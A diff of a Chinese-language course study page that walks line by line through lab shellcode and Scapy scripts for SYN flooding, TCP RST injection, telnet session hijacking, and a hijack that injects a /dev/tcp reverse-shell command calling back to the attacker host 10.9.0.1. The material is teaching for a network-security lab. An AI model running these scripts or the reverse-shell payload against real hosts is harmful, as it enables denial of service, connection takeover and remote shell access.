+  <p class="deep-note"><strong>栈的方向（为什么 push 顺序反着来）：</strong>内存高地址 → 低地址，栈向低地址长。C 字符串在内存中必须按“从首字符到尾字符”顺序排列，所以先压结尾 <code>\0</code>，再压最后 4 个字符，最后压开头；而 argv 数组也是同样，先压 NULL，再压最后一个指针，最后压第一个指针。记住“<strong>先结尾，后开头</strong>”。</p>
+
+  <h4 class="deep-h">mybash.s · 第 5–23 行：避免机器码中的 0x00</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab08-shellcode/code/mybash.s 第 5–23 行"><pre><code><span class="sn">   5</span>    xor eax, eax
+<span class="sn">   6</span>
+<span class="sn">   7</span>    ; Construct exactly &quot;/bin/bash&quot; without a zero byte in the code
+<span class="sn">   8</span>    push byte 0x68
+<span class="sn">   9</span>    push &quot;/bas&quot;
+<span class="sn">  10</span>    push &quot;/bin&quot;
+<span class="sn">  11</span>    mov ebx, esp
+<span class="sn">  12</span>
+<span class="sn">  13</span>    ; argv = {command, NULL}
+<span class="sn">  14</span>    push eax
+<span class="sn">  15</span>    push ebx
+<span class="sn">  16</span>    mov ecx, esp
+<span class="sn">  17</span>
+<span class="sn">  18</span>    ; envp = NULL
+<span class="sn">  19</span>    xor edx, edx
+<span class="sn">  20</span>
+<span class="sn">  21</span>    ; execve(command, argv, envp)
+<span class="sn">  22</span>    mov al, 0x0b
+<span class="sn">  23</span>    int 0x80</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>xor eax,eax</code></td><td>先把 EAX 清零；后面会用 EAX(push 0) 做字符串结尾、argv 结尾和 syscall 号。</td><td>清零同时服务于多处。</td></tr><tr><td><code>push byte 0x68</code></td><td><code>push byte</code> 用 1 字节立即数 0x68（字符 h）的短指令（操作码 6A 68，不含 0x00）。CPU 按有符号扩展压入 4 字节，低地址第一个字节是 0x68，高 3 字节是 0。</td><td><code>"h"</code> 是最后一个字符；把这 3 个 0 字节当作字符串的结尾。</td></tr><tr><td><code>push "/bas"</code> / <code>push "/bin"</code></td><td>再按尾部→开头压 4 字节块。</td><td>最终栈内存 = <code>/bin/bash\0</code>。</td></tr><tr><td><code>mov ebx,esp</code> / 后续 argv/envp/execve</td><td>与 mysh.s 的 11–23 行相同：EBX=路径，ECX=argv（push 0 + push ebx），EDX=0，EAX=11，int 0x80。</td><td>这解释了为什么每段 Shellcode 都先 <code>xor eax,eax</code> 再动手：它提供空字节来源，也顺便为 syscall 号清零。</td></tr></tbody></table></div>
+  <p class="deep-note">这里的 0x00 限制指 <strong>Shellcode 这段会被 strcpy 复制的字节里不能有 NUL</strong>，不是说内存中不能出现 0；恰恰相反，字符串结尾必须有 NUL，但它可以靠 <code>xor eax,eax</code>+<code>push eax</code> 在运行时写出来。</p>
+
+  <h4 class="deep-h">myargv.s · 第 7–36 行：argv 数组的完整顺序</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab08-shellcode/code/myargv.s 第 7–36 行"><pre><code><span class="sn">   7</span>    ; Build &quot;ls -la\0&quot;
+<span class="sn">   8</span>    push eax
+<span class="sn">   9</span>    push &quot; -la&quot;
+<span class="sn">  10</span>    push word 0x736c
+<span class="sn">  11</span>    mov esi, esp
+<span class="sn">  12</span>
+<span class="sn">  13</span>    ; Build &quot;-c\0&quot;
+<span class="sn">  14</span>    push eax
+<span class="sn">  15</span>    push word 0x632d
+<span class="sn">  16</span>    mov edi, esp
+<span class="sn">  17</span>
+<span class="sn">  18</span>    ; Build &quot;/bin//sh\0&quot;
+<span class="sn">  19</span>    push eax
+<span class="sn">  20</span>    push &quot;//sh&quot;
+<span class="sn">  21</span>    push &quot;/bin&quot;
+<span class="sn">  22</span>    mov ebx, esp
+<span class="sn">  23</span>
+<span class="sn">  24</span>    ; argv = {&quot;/bin//sh&quot;, &quot;-c&quot;, &quot;ls -la&quot;, NULL}
+<span class="sn">  25</span>    push eax
+<span class="sn">  26</span>    push esi
+<span class="sn">  27</span>    push edi
+<span class="sn">  28</span>    push ebx
+<span class="sn">  29</span>    mov ecx, esp
+<span class="sn">  30</span>
+<span class="sn">  31</span>    ; envp = NULL
+<span class="sn">  32</span>    xor edx, edx
+<span class="sn">  33</span>
+<span class="sn">  34</span>    ; execve(command, argv, envp)
+<span class="sn">  35</span>    mov al, 0x0b
+<span class="sn">  36</span>    int 0x80</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>push eax; push " -la"; push word 0x736c</code></td><td>先在栈上放 0；再 push 字符串 " -la"（前导空格是 4 字节）；<code>0x736c</code> 是小端 word，内存字节 <code>6c 73</code> = ASCII "ls"。</td><td>从 ESP 读：<code>ls</code> 然后 <code> -la</code> 然后 0 → 字符串 <code>"ls -la\0"</code>；<code>mov esi,esp</code> 把它的指针存入 esi。</td></tr><tr><td><code>push eax; push word 0x632d</code></td><td><code>0x632d</code> 小端为 <code>2d 63</code> = "-c"；末尾前面的 EAX=0 是 NUL。</td><td>得到第二个参数字符串 <code>"-c"</code>，指针存 edi。</td></tr><tr><td><code>push eax; push "//sh"; push "/bin"; mov ebx,esp</code></td><td>构造 <code>/bin//sh</code>；指针存 ebx。</td><td>与 mysh 一样；用 // 是为了正好 4 字节块。</td></tr><tr><td><code>push eax; push esi; push edi; push ebx; mov ecx,esp</code></td><td>从右到左：先 NULL，再 <code>"ls -la"</code> 的指针、再 <code>"-c"</code> 的指针、最后 <code>/bin//sh</code> 的指针；<code>mov ecx,esp</code> 指向首指针。</td><td>栈低地址到高地址 = ebx、edi、esi、eax → argv = {"/bin//sh","-c","ls -la",NULL}。若按相反顺序 push，argv[0] 就不是程序名了。</td></tr><tr><td><code>xor edx,edx; mov al,0x0b; int 0x80</code></td><td>envp=NULL，EAX=11，触发系统调用。</td><td>等价于 C 的 <code>execve("/bin//sh", {"/bin//sh","-c","ls -la",NULL}, NULL)</code>。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">myenv.s · 第 7–25、39–48 行：envp 也是指针数组</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab08-shellcode/code/myenv.s 第 7–25 行"><pre><code><span class="sn">   7</span>    ; Build &quot;aaa=1234\0&quot;
+<span class="sn">   8</span>    push eax
+<span class="sn">   9</span>    push &quot;1234&quot;
+<span class="sn">  10</span>    push &quot;aaa=&quot;
+<span class="sn">  11</span>    mov esi, esp
+<span class="sn">  12</span>
+<span class="sn">  13</span>    ; Build &quot;bbb=5678\0&quot;
+<span class="sn">  14</span>    push eax
+<span class="sn">  15</span>    push &quot;5678&quot;
+<span class="sn">  16</span>    push &quot;bbb=&quot;
+<span class="sn">  17</span>    mov edi, esp
+<span class="sn">  18</span>
+<span class="sn">  19</span>    ; Build exactly &quot;cccc=1234\0&quot; (no trailing space)
+<span class="sn">  20</span>    push eax
+<span class="sn">  21</span>    push &quot;1234&quot;
+<span class="sn">  22</span>    sub esp, 5
+<span class="sn">  23</span>    mov dword [esp], 0x63636363
+<span class="sn">  24</span>    mov byte [esp+4], 0x3d
+<span class="sn">  25</span>    mov ebp, esp</code></pre></div>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab08-shellcode/code/myenv.s 第 39–48 行"><pre><code><span class="sn">  39</span>    ; envp = {&quot;aaa=1234&quot;, &quot;bbb=5678&quot;, &quot;cccc=1234&quot;, NULL}
+<span class="sn">  40</span>    push eax
+<span class="sn">  41</span>    push ebp
+<span class="sn">  42</span>    push edi
+<span class="sn">  43</span>    push esi
+<span class="sn">  44</span>    mov edx, esp
+<span class="sn">  45</span>
+<span class="sn">  46</span>    ; execve(command, argv, envp)
+<span class="sn">  47</span>    mov al, 0x0b
+<span class="sn">  48</span>    int 0x80</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>push eax; push "1234"; push "aaa="; mov esi,esp</code></td><td>先 NUL、再尾部 "1234"、再开头 "aaa="，内存从低到高 → <code>"aaa=1234\0"</code>；esi 保存指针。</td><td>环境变量字符串是 <code>KEY=VALUE</code> 形式。</td></tr><tr><td><code>push eax; push "5678"; push "bbb="; mov edi,esp</code></td><td>同理得到 <code>"bbb=5678\0"</code>，edi 保存指针。</td><td>第二个环境变量。</td></tr><tr><td><code>sub esp, 5; mov dword [esp], 0x63636363; mov byte [esp+4], 0x3d</code></td><td><code>sub esp,5</code> 在栈顶腾出 5 字节；<code>dword [esp]</code> 写 4 字节 0x63="c" 四次；<code>byte [esp+4]</code> 写 0x3d="="；后面紧接之前压的 "1234" 和 NUL。</td><td>拼出 <code>"cccc=1234\0"</code> 且不借助含 0 的 8 字节常量；EBP 保存该指针。</td></tr><tr><td><code>push eax; push ebp; push edi; push esi; mov edx,esp</code></td><td>同样逆序把 3 个环境变量指针和 1 个 NULL 入栈，最后 ESP 指向 esi（aaa=...）；刚好得到 envp 数组。</td><td>内存顺序：<code>&"aaa=1234"</code>, <code>&"bbb=5678"</code>, <code>&"cccc=1234"</code>, NULL。edx 是 execve 的第三个参数。</td></tr><tr><td><code>mov al,0x0b; int 0x80</code></td><td>eax 仍为 0（前面 xor 后没改），置 al=11 后调用。</td><td>argv 在 ecx；envp 在 edx；路径在 ebx。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">myenv2.s · 第 5–8、36–38 行：call/pop 取数据地址</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab08-shellcode/code/myenv2.s 第 4–8 行"><pre><code><span class="sn">   4</span>_start:
+<span class="sn">   5</span>    jmp short two
+<span class="sn">   6</span>
+<span class="sn">   7</span>one:
+<span class="sn">   8</span>    pop ebx</code></pre></div>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab08-shellcode/code/myenv2.s 第 36–38 行"><pre><code><span class="sn">  36</span>two:
+<span class="sn">  37</span>    call one
+<span class="sn">  38</span>    db &quot;/usr/bin/envXPPP&quot;</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>jmp short two</code></td><td>无条件跳到下面的 <code>two:</code> 标签（第 36 行）。</td><td>先跳过 one 的代码，到 two 执行 call。</td></tr><tr><td><code>two: call one</code></td><td><code>call</code> 把下一条指令的地址（也就是紧跟我们放的数据）压栈，然后跳到 one。</td><td>call 的返回地址正好等于第 38 行数据的起始地址，这是“位置无关”的取地址办法。</td></tr><tr><td><code>one: pop ebx</code></td><td><code>pop</code> 从栈顶取出 4 字节放进 ebx，ESP 加回 4。</td><td>ebx 现在指向 <code>db "/usr/bin/envXPPP"</code> 数据区，不用写死绝对地址。</td></tr><tr><td><code>db ...</code> / <code>dd 0x41414141</code></td><td><code>db</code> 定义字节（这里是字符串和 X）；<code>dd</code> 定义 4 字节双字（占位，如 0x41414141 = "AAAA"）。</td><td>这些数据就在 Shellcode 指令之后，call/pop 使它可定位。</td></tr><tr><td><code>mov byte [ebx+12], al</code> 等</td><td><code>[ebx+12]</code> 是相对寻址；<code>al</code> 在 xor eax,eax 后是 0，这一行把字符串中用来占位的 X 改成 NUL。</td><td>把相邻的数据切成多个以 0 结尾的字符串/指针数组；后面把 argv/envp 指针写进预留的 dd 位置。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>32 位 vs 64 位：</strong>本任务全部是 32 位：<code>eax=11</code>，参数在 <code>ebx/ecx/edx</code>，用 <code>int 0x80</code>。64 位（mybash64.s）改用 <code>rax=59</code>，参数顺序 <code>rdi, rsi, rdx</code>，指令 <code>syscall</code>，不要混用。</p>
+</div>
+
+  <details class="source-quick-details"><summary>GitHub 行号速览（点击展开）</summary>
 <article class="source-file">
   <div class="source-file-head">
     <h3><a href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab08-shellcode/code/mysh.s" target="_blank" rel="noopener">mysh.s</a></h3>
@@ -210,7 +579,7 @@
   <p class="source-file-lead">可选加读：如果 Shellcode 里不能写死栈地址，就用 call/pop 自己拿数据的地址。</p>
   <ul class="source-lines"><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab08-shellcode/code/myenv2.s#L5-L8" target="_blank" rel="noopener">L5–8</a><strong>跳到数据区并 call 回来</strong>：<code>jmp short two</code> → 在 two 处 <code>call one</code> 会把下一条指令的地址压栈 → one 的 <code>pop ebx</code> 把这个地址拿到 ebx。</li><li><a class="source-line" href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab08-shellcode/code/myenv2.s#L36-L38" target="_blank" rel="noopener">L36–38</a><strong>数据放在 call 后面</strong>：<code>call one</code> 后面的 <code>db "/usr/bin/envXPPP"</code> 就是数据；ebx 会指向这个字符串。这就是 call/pop（位置无关）寻址。</li></ul>
   <div class="source-take"><strong>读完要能说：</strong>call 会把返回地址压栈，紧跟其后的数据地址就被 pop 出来；这样不必知道 Shellcode 在内存中的绝对地址。</div>
-</article>
+</article></details>
   <div class="source-exam"><strong>读完要能说：</strong>32 位 execve：eax=11，ebx=path，ecx=argv，edx=envp，int 0x80。字符串、指针数组都从后往前 push；argv/envp 都要用 NULL 结尾。</div>
   <div class="source-day-link"><a href="index.html?date=2026-12-26">打开这一天的学习计划 ↗</a></div>
 </section>
@@ -224,6 +593,89 @@
   </div>
   <p class="source-group-lead">四个脚本都在做“伪造四元组 + 算对 seq/ack + 带 payload”。先看 synflood 的随机化，再看 hijack 的 seq 公式。</p>
   
+<div class="deep-section">
+  <h3 class="deep-title">逐行语法 / 参数拆解</h3>
+  <p class="deep-intro">四个脚本都用 Scapy：<code>IP(...) / TCP(...)</code> 叠包；<code>pkt[TCP]</code> 取 TCP 层；<code>sniff()</code> 抓包；<code>send()</code> 发三层包。共同的难点是 TCP 序号：<code>seq</code> 是载荷第一个字节的序号，<code>ack</code> 是期望对方发来的下一个字节序号。</p>
+
+  <h4 class="deep-h">synflood.py · 第 10–18 行：随机化哪些字段</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab12-tcp-ip-attacks/code/synflood.py 第 10–18 行"><pre><code><span class="sn">  10</span>ip = IP(dst=&quot;10.9.0.5&quot;)          # victim
+<span class="sn">  11</span>tcp = TCP(dport=23, flags=&#x27;S&#x27;)   # telnet
+<span class="sn">  12</span>pkt = ip / tcp
+<span class="sn">  13</span>
+<span class="sn">  14</span>while True:
+<span class="sn">  15</span>    pkt[IP].src = str(IPv4Address(getrandbits(32)))   # 随机源 IP
+<span class="sn">  16</span>    pkt[TCP].sport = getrandbits(16)                  # 随机源端口
+<span class="sn">  17</span>    pkt[TCP].seq = getrandbits(32)                    # 随机序列号
+<span class="sn">  18</span>    send(pkt, verbose=0)</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>IP(dst="10.9.0.5")</code></td><td>IP 层，目的 IP 固定为实验 victim 10.9.0.5；未设 src，随后每轮改 <code>IP.src</code>。</td><td>10.9.0.5 是 lab 的 telnet 服务器，不是可任意攻击的公网主机。</td></tr><tr><td><code>TCP(dport=23, flags="S")</code></td><td><code>dport=23</code> 是目标端口（Telnet）；<code>flags="S"</code> 只置 SYN。</td><td>23 是实验服务器开放的 telnet 服务，服务进程会处理 SYN。</td></tr><tr><td><code>pkt = ip / tcp</code></td><td>把 IP 层和 TCP 层叠成一个可发送的包对象。</td><td>之后只改 pkt 的字段并反复发送；不需要每次重新构造。</td></tr><tr><td><code>while True:</code></td><td>无限循环，直到 Ctrl+C 或进程被杀。</td><td>SYN flood 要持续发包，没有终止条件。</td></tr><tr><td><code>pkt[IP].src = str(IPv4Address(getrandbits(32)))</code></td><td><code>getrandbits(32)</code> 生成 32 个随机位→一个 0..2³²−1 的整数；<code>IPv4Address(...)</code> 转成 IPv4 地址对象；<code>str()</code> 得到点分十进制字符串，赋给 <code>IP.src</code>。</td><td>每轮换一个随机源 IP，让服务器为不同“客户端”创建 TCB；服务器回的 SYN+ACK 发到伪造地址，不会有人回 ACK，半开队列越堆越满。</td></tr><tr><td><code>pkt[TCP].sport = getrandbits(16)</code></td><td>源端口字段取 16 位随机数（0–65535）。</td><td>换源端口使每条 SYN 看起来来自不同连接四元组，而不是同一客户端反复重传。</td></tr><tr><td><code>pkt[TCP].seq = getrandbits(32)</code></td><td>TCP 序列号也随机成 32 位。</td><td>让每个 SYN 像正常的初始序列号；服务器按 SYN 创建 TCB，不要求之前有连接。</td></tr><tr><td><code>send(pkt, verbose=0)</code></td><td><code>send()</code> 发三层包（自动走路由）；<code>verbose=0</code> 关闭 Scapy 打印。</td><td>循环中不等待响应，速度尽量快；不完整握手就是攻击的核心。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>为何能打满：</strong>服务器收到初始 SYN 时把 TCB 放进“半开连接队列”，等第三次握手 ACK。脚本只发 SYN、从不回 ACK；伪造的源 IP 又让服务器的 SYN+ACK 无人接收。大量不同四元组的半开项占满队列，新的正常 SYN 无法入队。防御是 SYN cookies：服务器把状态编码进 SYN+ACK 的初始序列号，不在队列存半开项。</p>
+
+  <h4 class="deep-h">rst.py · 第 9–19 行：用四元组和窗口内 seq 发 RST</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab12-tcp-ip-attacks/code/rst.py 第 9–19 行"><pre><code><span class="sn">   9</span>SERVER = &quot;10.9.0.5&quot;      # victim
+<span class="sn">  10</span>CLIENT = &quot;10.9.0.7&quot;      # telnet 客户端(user2)
+<span class="sn">  11</span>SPORT = 45250            # 抓包得到的客户端端口
+<span class="sn">  12</span>SEQ = 923696642          # 抓包得到的 next sequence number
+<span class="sn">  13</span>
+<span class="sn">  14</span>ip = IP(src=CLIENT, dst=SERVER)
+<span class="sn">  15</span>tcp = TCP(sport=SPORT, dport=23, flags=&quot;R&quot;, seq=SEQ)
+<span class="sn">  16</span>pkt = ip / tcp
+<span class="sn">  17</span>
+<span class="sn">  18</span>ls(pkt)
+<span class="sn">  19</span>send(pkt, verbose=0)</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>SERVER = "10.9.0.5"</code> / <code>CLIENT = "10.9.0.7"</code></td><td>服务器/客户端的 IP；这两个常量决定伪造包的方向。</td><td>取自实验环境：10.9.0.5 是 telnet 服务；10.9.0.7 是真实 telnet 客户端。</td></tr><tr><td><code>SPORT = 45250</code></td><td>客户端这一侧的 TCP 源端口，必须来自实际抓包。</td><td>RST 是连接四元组的一部分；换成另一个端口，服务器会认为不是当前会话的 RST，不生效。</td></tr><tr><td><code>SEQ = 923696642</code></td><td>从抓包得到的、服务器当前期望/接收窗口内的序列号。</td><td>这是针对那一刻连接的实测值；连接再发数据、或换了会话就会过期。这也是为什么容易出现“固定版本失败”。</td></tr><tr><td><code>ip = IP(src=CLIENT, dst=SERVER)</code></td><td>IP 源地址伪装成客户端，目的地址是服务器。</td><td>服务器只认“客户端 → 服务器”的 RST；如果 src 不写，默认本机攻击者 IP，会被拒绝。</td></tr><tr><td><code>tcp = TCP(sport=SPORT, dport=23, flags="R", seq=SEQ)</code></td><td><code>sport</code>=客户端端口，<code>dport</code>=23 服务端口；<code>flags="R"</code> 置 RST；<code>seq</code> 用上面的窗口内值。没有设 ack，Scapy 默认 0。</td><td>RST 不必带 ACK；关键是四元组匹配且 seq 落在接收窗口内。</td></tr><tr><td><code>pkt = ip / tcp</code> / <code>ls(pkt)</code></td><td><code>/</code> 叠层；<code>ls()</code> 是 Scapy 的列出字段工具（只打印，不发包）。</td><td>可用来肉眼确认改的字段是否生效。</td></tr><tr><td><code>send(pkt, verbose=0)</code></td><td>发送这个伪造的 RST 三层包。</td><td>服务器收到后立即断开 A–B 的 TCP 连接（四层挥手被跳过）。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">hijack.py · 第 19–30 行：嗅探一包，再注入</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab12-tcp-ip-attacks/code/hijack.py 第 19–30 行"><pre><code><span class="sn">  19</span>pkt = sniff(iface=IFACE,
+<span class="sn">  20</span>            filter=f&quot;tcp and src host {CLIENT} and dst host {SERVER} and dst port 23&quot;,
+<span class="sn">  21</span>            count=1)[0]
+<span class="sn">  22</span>
+<span class="sn">  23</span>sport = pkt[TCP].sport
+<span class="sn">  24</span>seq = pkt[TCP].seq + len(pkt[TCP].payload)
+<span class="sn">  25</span>ack = pkt[TCP].ack
+<span class="sn">  26</span>print(f&quot;sport={sport} seq={seq} ack={ack} len={len(pkt[TCP].payload)}&quot;)
+<span class="sn">  27</span>
+<span class="sn">  28</span>send(IP(src=CLIENT, dst=SERVER) /
+<span class="sn">  29</span>     TCP(sport=sport, dport=23, flags=&quot;PA&quot;, seq=seq, ack=ack) / CMD,
+<span class="sn">  30</span>     verbose=0)</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>sniff(iface=IFACE, filter=..., count=1)[0]</code></td><td><code>sniff()</code> 抓包；<code>iface=IFACE</code> 网卡，<code>filter=</code> 是 BPF 语法字符串，<code>count=1</code> 只取一个包就停。返回值是包列表，<code>[0]</code> 取第一个。</td><td>要注入已建立连接，必须等客户端真的发来一个包（比如回车）。<code>count=1</code> 使脚本在抓到一个合法包后立刻继续，减少序号过期。</td></tr><tr><td><code>"tcp and src host {CLIENT} and dst host {SERVER} and dst port 23"</code></td><td>BPF 过滤：TCP、源地址=客户端、目的地址=服务器、目的端口 23。等价于“客户端发给 telnet 服务器的数据包”。</td><td>只抓客户端→服务器的包；它的 <code>seq</code> 才是客户端下一次发送要接上的序列号，<code>sport</code> 才是要沿用的源端口。</td></tr><tr><td><code>sport = pkt[TCP].sport</code></td><td>读 TCP 层的源端口字段（本次连接的客户端源端口）。</td><td>劫持包必须沿用原连接的这个 sport，服务器才把注入内容当同一会话。</td></tr><tr><td><code>seq = pkt[TCP].seq + len(pkt[TCP].payload)</code></td><td><code>pkt[TCP].seq</code> 是这段载荷第一个字节的序号；<code>pkt[TCP].payload</code> 是应用载荷（这里是 Telnet 输入的字节），<code>len()</code> 是字节数。<strong>下一个序号 = 首序号 + 载荷长度</strong>。</td><td>若直接复制旧 seq，服务器会认为重叠/过期；必须加到“下一个要接收的字节”。回车字符 <code>\r\n</code> 也算在 payload 长度里。</td></tr><tr><td><code>ack = pkt[TCP].ack</code></td><td>读客户端对服务器的确认号，也就是客户端期望从服务器收到的下一个字节序号。</td><td>伪造的客户端→服务器包要带同一个 ack，表示“我仍确认收到这里”；没有服务器的新数据，ack 不必增加。</td></tr><tr><td><code>TCP(..., flags="PA", seq=seq, ack=ack)</code></td><td><code>flags="PA"</code> 是 PSH+ACK：告诉服务器“数据请尽快交付，并且 ACK 字段有效”。<code>seq</code>/<code>ack</code> 用刚算的两个值。</td><td>不要写 <code>"S"</code>：那不是已有连接的续传。PA 是携带数据的常见报文。</td></tr><tr><td><code>... / CMD</code></td><td>在 IP/TCP 后面用 <code>/</code> 再叠一层 <code>CMD</code>（bytes，如 <code>b"id &gt; /tmp/id.txt\n"</code>）；成为 TCP 载荷。</td><td>末尾的 <code>\n</code> 是 Telnet 的“回车/提交”；不带换行命令不会执行。</td></tr><tr><td><code>send(...)</code></td><td>发送三层伪造包。</td><td>包的源 IP/源端口是客户端、seq/ack 对齐，服务器会把它当作客户端继续发送的输入。</td></tr></tbody></table></div>
+
+  <h4 class="deep-h">reverseshell.py · 第 11、15–26 行：把命令换成反向 Shell</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab12-tcp-ip-attacks/code/reverseshell.py 第 11–26 行"><pre><code><span class="sn">  11</span>CMD = b&quot;/bin/bash -i &gt; /dev/tcp/10.9.0.1/9090 0&lt;&amp;1 2&gt;&amp;1\n&quot;
+<span class="sn">  12</span>
+<span class="sn">  13</span>print(&quot;listening on&quot;, IFACE, &quot;-- 现在去 telnet 窗口按一下回车&quot;)
+<span class="sn">  14</span>
+<span class="sn">  15</span>pkt = sniff(iface=IFACE,
+<span class="sn">  16</span>            filter=f&quot;tcp and src host {CLIENT} and dst host {SERVER} and dst port 23&quot;,
+<span class="sn">  17</span>            count=1)[0]
+<span class="sn">  18</span>
+<span class="sn">  19</span>sport = pkt[TCP].sport
+<span class="sn">  20</span>seq = pkt[TCP].seq + len(pkt[TCP].payload)
+<span class="sn">  21</span>ack = pkt[TCP].ack
+<span class="sn">  22</span>print(f&quot;sport={sport} seq={seq} ack={ack}&quot;)
+<span class="sn">  23</span>
+<span class="sn">  24</span>send(IP(src=CLIENT, dst=SERVER) /
+<span class="sn">  25</span>     TCP(sport=sport, dport=23, flags=&quot;PA&quot;, seq=seq, ack=ack) / CMD,
+<span class="sn">  26</span>     verbose=0)</code></pre></div>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>CMD = b"/bin/bash -i &gt; /dev/tcp/10.9.0.1/9090 0&lt;&amp;1 2&gt;&amp;1\n"</code></td><td><code>b"..."</code> 是 bytes 字面量。命令内容：启动交互式 bash（<code>-i</code>），把 stdout 重定向到 <code>/dev/tcp/10.9.0.1/9090</code>（bash 内置的 TCP 伪文件），再把 stdin 接到 stdout（<code>0&lt;&amp;1</code>），stderr 接到 stdout（<code>2&gt;&amp;1</code>）。</td><td>10.9.0.1 是攻击机/宿主机，9090 是提前 <code>nc -lnv 9090</code> 监听的端口。重定向后 bash 的输入输出来回通过这条 TCP 连接。</td></tr><tr><td><code>sniff(...)</code> / <code>seq = pkt.seq + len(payload)</code> / <code>ack = pkt.ack</code></td><td>与 hijack.py 完全相同的嗅探和序号计算。</td><td>这里 sniffer 抓的是客户端→服务器的包；源端口、seq、ack 都从这一包取。</td></tr><tr><td><code>send(IP(src=CLIENT, dst=SERVER) / TCP(..., flags="PA", seq=seq, ack=ack) / CMD)</code></td><td>与 hijack.py 相同的注入方式，区别只是 TCP 载荷 <code>CMD</code> 改成反向 shell 命令。</td><td>先嗅探的包是客户端向服务器按回车，我们趁此把命令注入服务器方向；服务器会执行并回连攻击机 9090。</td></tr></tbody></table></div>
+  <p class="deep-note"><strong>远端 shell 与反向 shell：</strong>正向 shell 是你连目标；反向 shell 是目标主动连回你。命令里 <code>0&lt;&amp;1</code> 让 stdin 从同一 socket 读，<code>2&gt;&amp;1</code> 合并 stderr，<code>/dev/tcp</code> 是 bash 的 TCP 客户端。必须先在本机监听 9090，否则连接被拒绝。</p>
+
+  <h4 class="deep-h">rst_auto.py · 第 15–25 行：为什么要自动算 seq</h4>
+  <div class="sr-snippet" role="group" aria-label="源代码 lab12-tcp-ip-attacks/code/rst_auto.py 第 15–25 行"><pre><code><span class="sn">  15</span>pkt = sniff(iface=IFACE,
+<span class="sn">  16</span>            filter=f&quot;tcp and src host {CLIENT} and dst host {SERVER} and dst port 23&quot;,
+<span class="sn">  17</span>            count=1)[0]
+<span class="sn">  18</span>
+<span class="sn">  19</span>seq = pkt[TCP].seq + len(pkt[TCP].payload)
+<span class="sn">  20</span>ack = pkt[TCP].ack
+<span class="sn">  21</span>print(f&quot;sport={pkt[TCP].sport} seq={seq} ack={ack}&quot;)
+<span class="sn">  22</span>
+<span class="sn">  23</span>ip = IP(src=CLIENT, dst=SERVER)
+<span class="sn">  24</span>tcp = TCP(sport=pkt[TCP].sport, dport=23, flags=&quot;R&quot;, seq=seq)
+<span class="sn">  25</span>send(ip / tcp, verbose=0)</code></pre></div>
+  <p class="deep-lead"><code>rst.py</code> 的 SPORT/SEQ 是手工填写的，时间一久连接状态变化就会 outdated。这里的 <code>sniff</code> 抓到客户端→服务器的一包后，用和 hijack 相同的公式 <code>seq = pkt[TCP].seq + len(payload)</code> 计算“下一个客户端序号”，立刻设置 <code>flags="R"</code> 发出去。</p>
+  <div class="sr-table-wrap"><table class="sr-param-table"><thead><tr><th>语法 / 参数</th><th>含义</th><th>为什么是这个值 / 注意</th></tr></thead><tbody><tr><td><code>sniff(iface=IFACE, filter=..., count=1)[0]</code></td><td>抓客户端→服务器、目的端口 23 的下一包（同 hijack）。</td><td>用当前会话现场数据，不用手抄固定常量。</td></tr><tr><td><code>seq = pkt[TCP].seq + len(pkt[TCP].payload)</code></td><td>下一个期望的客户端序号。</td><td>这个值才在服务器当前接收窗口内，避免过期导致 RST 无效。</td></tr><tr><td><code>TCP(sport=pkt[TCP].sport, dport=23, flags="R", seq=seq)</code></td><td>源端口也取抓到的同一连接源端口。</td><td>RST 的 4 元组必须与当前连接匹配。</td></tr></tbody></table></div>
+</div>
+
+  <details class="source-quick-details"><summary>GitHub 行号速览（点击展开）</summary>
 <article class="source-file">
   <div class="source-file-head">
     <h3><a href="https://github.com/syc13901-cyber/network-attack-and-defense/blob/main/lab12-tcp-ip-attacks/code/synflood.py" target="_blank" rel="noopener">synflood.py</a></h3>
@@ -268,7 +720,7 @@
   <p class="source-file-lead">日程明确点名的四个文件之外，这个短脚本也很值得看：它把“手工填 seq”换成嗅探自动值。</p>
